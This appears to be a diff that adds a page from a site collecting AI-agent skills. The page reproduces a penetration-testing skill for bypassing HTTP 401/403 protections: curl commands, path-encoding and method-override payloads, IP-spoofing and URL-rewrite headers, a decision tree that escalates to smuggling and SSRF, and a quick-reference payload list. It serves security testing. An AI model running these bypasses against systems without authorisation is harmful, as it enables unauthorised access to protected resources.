@@ -1,0 +1,207 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Use when protected HTTP routes return 401 or 403.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>401/403 Bypass Techniques · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>401/403 Bypass Techniques</h1>
+<p class="lede">Use when protected HTTP routes return 401 or 403.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-401-403-bypass-techniques-341c93e7bc/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-401-403-bypass-techniques-341c93e7bc-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/401-403-bypass/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/401-403-bypass/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>A bypass candidate appears when two HTTP-processing layers (CDN, reverse proxy, web server, framework) decide differently about the same request. The useful signal is a change in routing or protected content, not a status code alone.</p><h4>When to Use</h4><ul><li>A known route returns <code>401 Unauthorized</code> or <code>403 Forbidden</code>.</li><li>A reverse proxy, WAF, API gateway, or CDN sits in front of the application.</li><li>Frontend and backend normalize paths, methods, or headers differently.</li><li>IIS, Tomcat, Spring, Apache, Nginx, or WebDAV routing is visible.</li><li>Equivalent requests return different status, headers, or body, hinting at a routing differential.</li></ul><h4>Prerequisites</h4><ul><li>An HTTP client that preserves raw paths: <code>curl --path-as-is</code> or Burp Repeater.</li><li>A denied baseline request plus a marker for the expected protected content.</li><li>Optional tooling: <code>byp4xx</code>, <code>dirsearch</code>, <code>feroxbuster</code>, Burp Intruder, <code>nghttp</code>, <code>nc</code>.</li></ul><h4>How to Run</h4><pre><code class="language-bash">TARGET=&quot;https://target.example&quot;
+PATH_DENIED=&quot;/admin&quot;
+OUTDIR=&quot;${OUTPUT_DIR:-./output}/401-403&quot;
+mkdir -p &quot;$OUTDIR&quot;
+
+# Denied baseline: record status, headers, and body for comparison.
+curl -sS --path-as-is --max-time 10 \
+  -D &quot;$OUTDIR/baseline.headers&quot; -o &quot;$OUTDIR/baseline.body&quot; \
+  -w &#x27;status=%{http_code} bytes=%{size_download} redirect=%{redirect_url}\n&#x27; \
+  &quot;$TARGET$PATH_DENIED&quot;
+
+# Compare candidates against the baseline.
+curl -sS --path-as-is --max-time 10 -i &quot;$TARGET/./${PATH_DENIED#/}&quot;
+curl -sS --path-as-is --max-time 10 -i -X OPTIONS &quot;$TARGET$PATH_DENIED&quot;
+curl -sS --path-as-is --max-time 10 -i -H &#x27;X-Forwarded-For: 127.0.0.1&#x27; &quot;$TARGET$PATH_DENIED&quot;</code></pre><p>For each candidate, compare status, <code>Location</code>, body length, title, and a protected-content marker against the baseline.</p><h4>Procedure</h4><h5>1. Path Manipulation Bypasses</h5><p>The core idea: the reverse proxy/WAF checks one path format, but the backend normalizes differently. The <code>✓</code> marks request forms that commonly reach the backend through a different route; a <code>200</code> alone is not proof of access (see Verification).</p><h6>1.1 Trailing Slash / Missing Slash</h6><pre><code>/admin      → 403
+/admin/     → 200  ✓ (trailing slash)
+/admin/.    → 200  ✓ (trailing dot)</code></pre><h6>1.2 Case Sensitivity</h6><pre><code>/admin      → 403
+/Admin      → 200  ✓
+/ADMIN      → 200  ✓
+/aDmIn      → 200  ✓</code></pre><p>Works when: proxy rule is case-sensitive but backend is case-insensitive (common on Windows/IIS).</p><h6>1.3 URL Encoding</h6><pre><code>/admin          → 403
+/%61dmin        → 200  ✓ (encode &#x27;a&#x27;)
+/admi%6e        → 200  ✓ (encode &#x27;n&#x27;)
+/%61%64%6d%69%6e → 200  ✓ (full encode)</code></pre><h6>1.4 Double URL Encoding</h6><pre><code>/admin              → 403
+/%2561dmin          → 200  ✓ (%25 = %, decoded twice: %61 → a)
+/admin%252f         → 200  ✓
+/admin..%252f       → 200  ✓</code></pre><h6>1.5 Unicode / UTF-8 Encoding</h6><pre><code>/admin          → 403
+/admi%C0%AE     → 200  ✓ (overlong UTF-8 for &#x27;.&#x27;)
+/admi%C0%6E     → 200  ✓ (overlong UTF-8 for &#x27;n&#x27;)
+/%C0%AFadmin    → 200  ✓ (overlong UTF-8 for &#x27;/&#x27;)</code></pre><p>Modern UTF-8 decoders reject overlong forms; these target legacy parsers and mixed decoding chains.</p><h6>1.6 Dot-Segment / Path Traversal</h6><pre><code>/admin          → 403
+/./admin        → 200  ✓
+//admin         → 200  ✓
+/admin/./       → 200  ✓
+/.//admin       → 200  ✓
+/admin..;/      → 200  ✓ (Tomcat path parameter)</code></pre><h6>1.7 Null Byte</h6><pre><code>/admin          → 403
+/admin%00       → 200  ✓
+/admin%00.json  → 200  ✓
+/%00/admin      → 200  ✓</code></pre><p>Relevant to older native modules; modern managed runtimes usually reject embedded NUL bytes.</p><h6>1.8 Path Parameter Injection</h6><pre><code>/admin          → 403
+/admin;foo=bar  → 200  ✓ (Tomcat/Java treats ; as path param)
+/admin;         → 200  ✓
+/admin;x        → 200  ✓</code></pre><h6>1.9 Trailing Special Characters</h6><pre><code>/admin%20 (space)  /admin%09 (tab)   /admin? (empty query)
+/admin.json        /admin.html       /admin/~</code></pre><h6>1.10 Backslash (Windows/IIS)</h6><pre><code>/admin\    /admin\..\/    \..\admin</code></pre><h6>1.11 Combined Path Tricks</h6><pre><code>///admin///    /./admin/./    /admin/..;/admin (Tomcat)    /%2e/admin</code></pre><h5>2. HTTP Method Bypass</h5><h6>2.1 Direct Method Change</h6><pre><code>GET  /admin → 403
+POST /admin → 200  ✓
+PUT  /admin → 200  ✓
+PATCH /admin → 200  ✓
+DELETE /admin → 200  ✓
+OPTIONS /admin → 200  ✓ (may leak allowed methods)
+TRACE /admin → 200  ✓ (may reflect headers — XST)
+HEAD /admin → 200  ✓ (bodyless response; does not by itself confirm access to the protected body)</code></pre><h6>2.2 Method Override Headers</h6><p>When the proxy blocks by method, but the backend reads override headers:</p><pre><code class="language-http">GET /admin HTTP/1.1
+X-HTTP-Method-Override: PUT
+
+GET /admin HTTP/1.1
+X-Method-Override: POST
+
+GET /admin HTTP/1.1
+X-HTTP-Method: DELETE
+
+POST /admin HTTP/1.1
+X-HTTP-Method-Override: PATCH
+_method=PUT  (in POST body — Rails, Laravel)</code></pre><h6>2.3 Custom / Invalid Methods</h6><pre><code>FOOBAR /admin HTTP/1.1     → some ACLs only check GET/POST
+GETS /admin HTTP/1.1       → typo-like methods may bypass
+CONNECT /admin HTTP/1.1    → proxy may tunnel
+PROPFIND /admin HTTP/1.1   → WebDAV method
+MOVE /admin HTTP/1.1       → WebDAV method</code></pre><h5>3. Header-Based Bypass</h5><h6>3.1 URL Rewrite Headers (Reverse Proxy / IIS ARR)</h6><p>These headers tell the backend the &quot;real&quot; URL, bypassing proxy-level path checks:</p><pre><code class="language-http">GET / HTTP/1.1
+X-Original-URL: /admin
+
+GET / HTTP/1.1
+X-Rewrite-URL: /admin</code></pre><p>The proxy sees <code>GET /</code> (allowed), but the backend routes to <code>/admin</code>.</p><h6>3.2 IP Spoofing Headers (Whitelist Bypass)</h6><p>Headers to try (each with values <code>127.0.0.1</code>, <code>10.0.0.1</code>, <code>0.0.0.0</code>, <code>::1</code>):</p><pre><code class="language-http">X-Forwarded-For | X-Real-IP | X-Originating-IP | X-Remote-IP
+X-Remote-Addr | X-Client-IP | True-Client-IP | Cluster-Client-IP
+X-ProxyUser-IP | X-Custom-IP-Authorization | Forwarded: for=127.0.0.1</code></pre><p>IP encoding variants: <code>0177.0.0.1</code> (octal), <code>2130706433</code> (decimal), <code>0x7f000001</code> (hex), <code>localhost</code></p><h6>3.3 Other Header Tricks</h6><pre><code class="language-http">Referer: https://target.com/admin     # Referrer check bypass
+Origin: https://target.com             # Origin check bypass
+Host: localhost                         # Host header manipulation
+X-Forwarded-Host: localhost            # Forwarded host
+Content-Type: application/json         # Content-type switch
+X-Requested-With: XMLHttpRequest       # AJAX flag</code></pre><h5>4. Protocol Version Bypass</h5><pre><code class="language-http"># HTTP/1.0 (some ACLs only apply to HTTP/1.1)
+GET /admin HTTP/1.0
+
+# HTTP/0.9 (extremely legacy — no headers)
+GET /admin
+
+# HTTP/2 pseudo-header tricks
+:method: GET
+:path: /admin
+:authority: target.com
+# See the hunt-http-smuggling skill for H2-specific bypasses, including h2c upgrade.</code></pre><h5>5. Verb Tampering + Path Combination</h5><p>Combine multiple techniques for higher success rate:</p><pre><code class="language-http">POST / HTTP/1.1                          # method override + URL rewrite
+X-Original-URL: /admin
+X-HTTP-Method-Override: GET
+
+GET /%61dmin HTTP/1.1                    # IP spoof + path encoding
+X-Forwarded-For: 127.0.0.1
+
+GET /Admin HTTP/1.0                      # protocol + case + IP spoof
+X-Forwarded-For: 127.0.0.1</code></pre><h5>6. Technology-Specific Bypasses</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Server</th><th scope="col" style="text-align:left">Key Tricks</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Apache</strong></td><td style="text-align:left"><code>/admin/</code> (trailing slash), <code>/.admin</code> (dot prefix), <code>/admin%0d</code> (CR)</td></tr><tr><td style="text-align:left"><strong>Nginx</strong></td><td style="text-align:left"><code>/Admin</code> (case), <code>/admin../</code> (normalization), <code>X-Original-URL: /admin</code></td></tr><tr><td style="text-align:left"><strong>IIS/ASP.NET</strong></td><td style="text-align:left"><code>/admin;.css</code> (path param+ext), <code>/admin\</code> (backslash), <code>/admin::$DATA</code> (ADS), <code>/admin%20</code></td></tr><tr><td style="text-align:left"><strong>Tomcat/Java</strong></td><td style="text-align:left"><code>/admin;foo</code> (path param), <code>/admin..;/</code> (traversal), <code>/;/admin</code> (empty param)</td></tr><tr><td style="text-align:left"><strong>Spring</strong></td><td style="text-align:left"><code>/admin.anything</code> (suffix matching, older), <code>/admin/</code> (trailing slash)</td></tr></tbody></table></div><h5>7. Automated Tools</h5><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Tool</th><th scope="col" style="text-align:left">Purpose</th><th scope="col" style="text-align:left">URL</th></tr></thead><tbody><tr><td style="text-align:left"><strong>byp4xx</strong></td><td style="text-align:left">Comprehensive 403 bypass scanner</td><td style="text-align:left">github.com/lobuhi/byp4xx</td></tr><tr><td style="text-align:left"><strong>dirsearch</strong></td><td style="text-align:left">Directory brute-force with encoding variants</td><td style="text-align:left">github.com/maurosoria/dirsearch</td></tr><tr><td style="text-align:left"><strong>feroxbuster</strong></td><td style="text-align:left">Recursive content discovery</td><td style="text-align:left">github.com/epi052/feroxbuster</td></tr><tr><td style="text-align:left"><strong>Burp Intruder</strong></td><td style="text-align:left">Custom payload lists for manual testing</td><td style="text-align:left">portswigger.net</td></tr></tbody></table></div><h6>byp4xx usage</h6><pre><code class="language-bash"># Basic usage: attempts path, method, header, and protocol variants.
+byp4xx -m 10 --rate 5 -xD &quot;https://target.com/admin&quot;
+
+# Output shows all attempted bypasses and their response codes.
+# Treat 200/301/302 rows as candidates; confirm each against the baseline.</code></pre><h5>8. Decision Tree</h5><pre><code>Got 401 or 403 on a path?
+│
+├── Try PATH MANIPULATION first (highest success rate)
+│   ├── /path/      (trailing slash)
+│   ├── /PATH       (case change)
+│   ├── /path%20    (trailing space)
+│   ├── /./path     (dot segment)
+│   ├── //path      (double slash)
+│   ├── /path;x     (path parameter — Java/Tomcat)
+│   ├── /path..;/   (Tomcat specific)
+│   ├── /%2e/path   (encoded dot)
+│   ├── /path%00    (null byte)
+│   ├── /path%23    (encoded hash)
+│   └── Result? → status/body differ from baseline = candidate
+│
+├── Path tricks failed → Try METHOD BYPASS
+│   ├── POST/PUT/PATCH/DELETE/OPTIONS
+│   ├── HEAD (bodyless GET — verify body access separately)
+│   ├── X-HTTP-Method-Override: PUT
+│   └── TRACE (may reflect auth headers — XST)
+│
+├── Method tricks failed → Try HEADER BYPASS
+│   ├── X-Original-URL: /path      (reverse proxy/IIS rewrite)
+│   ├── X-Rewrite-URL: /path       (same concept)
+│   ├── X-Forwarded-For: 127.0.0.1 (IP whitelist)
+│   ├── X-Real-IP: 127.0.0.1
+│   ├── True-Client-IP: 127.0.0.1
+│   └── Referer: https://target.com/path
+│
+├── Header tricks failed → Try PROTOCOL BYPASS
+│   ├── HTTP/1.0 instead of 1.1
+│   ├── HTTP/2 h2c smuggling (hunt-http-smuggling)
+│   └── WebSocket upgrade
+│
+├── Single techniques failed → Try COMBINATIONS
+│   ├── Method + Path: POST /PATH/
+│   ├── Header + Path: X-Forwarded-For + /path%20
+│   ├── All three: POST + X-Original-URL + IP headers
+│   └── Protocol + Path: HTTP/1.0 + encoded path
+│
+├── All bypasses failed → Consider ALTERNATIVE APPROACHES
+│   ├── Request smuggling (hunt-http-smuggling) → smuggle past ACL
+│   ├── SSRF (hunt-ssrf) → access from server
+│   ├── IDOR (hunt-idor) → access data directly
+│   └── Auth flaws (hunt-auth-bypass) → login bypass
+│
+└── Automated scan with byp4xx for completeness</code></pre><h4>Quick Reference — Key Payloads</h4><pre><code class="language-http"># Top 10 quick-wins (try these first)
+GET /admin/     HTTP/1.1        # trailing slash
+GET /Admin      HTTP/1.1        # case change
+GET /admin%20   HTTP/1.1        # trailing space
+GET /./admin    HTTP/1.1        # dot segment
+GET //admin     HTTP/1.1        # double slash
+POST /admin     HTTP/1.1        # method change
+GET / HTTP/1.1                  # X-Original-URL bypass
+X-Original-URL: /admin
+GET /admin HTTP/1.1             # IP whitelist bypass
+X-Forwarded-For: 127.0.0.1
+GET /admin;.css HTTP/1.1        # IIS path param
+GET /admin..;/ HTTP/1.1         # Tomcat bypass</code></pre><h4>Pitfalls</h4><ul><li>A <code>200</code> may be a login page, generic error, WAF challenge, SPA shell, or cached public response.</li><li>A <code>301</code>/<code>302</code> may only redirect to authentication; inspect <code>Location</code> and the destination body.</li><li><code>HEAD</code> has no body; <code>OPTIONS</code> and <code>TRACE</code> expose method behavior, not the protected content.</li><li>CDN, proxy, server, framework, and application layers may each normalize differently; identify the layer responsible for a change.</li><li>Browsers and CLI clients normalize URLs differently; use <code>--path-as-is</code>.</li><li>Some clients and servers collapse <code>//</code> and dot-segments before any check runs, so a candidate can hit the wire as the plain baseline path; confirm the raw request target (Burp Repeater shows what was actually sent).</li><li>Legacy parser forms only work where a compatible parser exists.</li><li>Cache hits can make distinct requests look identical or a candidate look successful without reaching the protected handler.</li></ul><h4>Verification</h4><ul><li>Compare every candidate with the denied baseline: status, reason phrase, <code>Location</code>, <code>WWW-Authenticate</code>, <code>Allow</code>, cache and content-type headers, title, body length, and protected-content markers.</li><li>Repeat with a cache buster when cache behavior is ambiguous.</li><li>A bypass is confirmed when the candidate reaches protected content or behavior the baseline cannot reach; a status change alone is an observation, not a bypass.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/401-403-bypass">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>401-403-bypass-techniques</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 f0f1e708631a54185b7db9071cefb639894876152d6b9d4c433de00e4fee8352</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
